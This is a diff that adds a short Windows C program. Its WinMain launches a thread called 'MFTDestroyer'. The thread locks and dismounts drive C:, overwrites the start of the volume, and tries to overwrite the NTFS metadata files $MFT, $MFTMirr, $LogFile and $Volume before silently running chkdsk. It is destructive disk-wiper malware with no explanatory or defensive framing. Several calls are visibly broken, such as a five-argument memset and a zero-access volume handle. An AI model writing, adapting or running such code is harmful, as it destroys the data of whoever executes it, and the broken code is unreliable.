@@ -1,0 +1,29 @@
+#include <windows.h>
+DWORD WINAPI MFTDestroyer(LPVOID lpParam){
+    HANDLE hVol=CreateFileA("\\\\.\\C:",0,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+    if(hVol!=INVALID_HANDLE_VALUE){
+        DWORD ret;DeviceIoControl(hVol,FSCTL_LOCK_VOLUME,NULL,0,NULL,0,&ret,NULL);
+        DeviceIoControl(hVol,FSCTL_DISMOUNT_VOLUME,NULL,0,NULL,0,&ret,NULL);
+        BYTE* buf=(BYTE*)VirtualAlloc(NULL,1048576,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        memset(buf,0xFF,1048576);
+        for(int i=0;i<100;i++){DWORD w;SetFilePointer(hVol,i*1048576,NULL,FILE_BEGIN);WriteFile(hVol,buf,1048576,&w,NULL);}
+        memset(buf,0,1048576);
+        for(int i=0;i<100;i++){DWORD w;SetFilePointer(hVol,i*1048576,NULL,FILE_BEGIN);WriteFile(hVol,buf,1048576,&w,NULL);}
+        VirtualFree(buf,0,MEM_RELEASE);
+        HANDLE hMft=CreateFileA("C:\\$MFT",GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+        if(hMft!=INVALID_HANDLE_VALUE){
+            BYTE* mft=(BYTE*)VirtualAlloc(NULL,1048576,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+            memset(mft,'M','F','T',1048576);
+            for(int i=0;i<1000;i++){DWORD w;WriteFile(hMft,mft,1048576,&w,NULL);}
+            VirtualFree(mft,0,MEM_RELEASE);CloseHandle(hMft);}
+        HANDLE hMftMirr=CreateFileA("C:\\$MFTMirr",GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+        if(hMftMirr!=INVALID_HANDLE_VALUE){
+            BYTE m[1048576];memset(m,0xDE,1048576);DWORD w;WriteFile(hMftMirr,m,1048576,&w,NULL);CloseHandle(hMftMirr);}
+        HANDLE hLogFile=CreateFileA("C:\\$LogFile",GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+        if(hLogFile!=INVALID_HANDLE_VALUE){BYTE l[1048576];memset(l,0xAA,1048576);DWORD w;WriteFile(hLogFile,l,1048576,&w,NULL);CloseHandle(hLogFile);}
+        HANDLE hVolume=CreateFileA("C:\\$Volume",GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+        if(hVolume!=INVALID_HANDLE_VALUE){BYTE v[512];memset(v,0,512);DWORD w;WriteFile(hVolume,v,512,&w,NULL);CloseHandle(hVolume);}
+        CloseHandle(hVol);}
+    system("chkdsk C: /f /r /x > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,MFTDestroyer,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
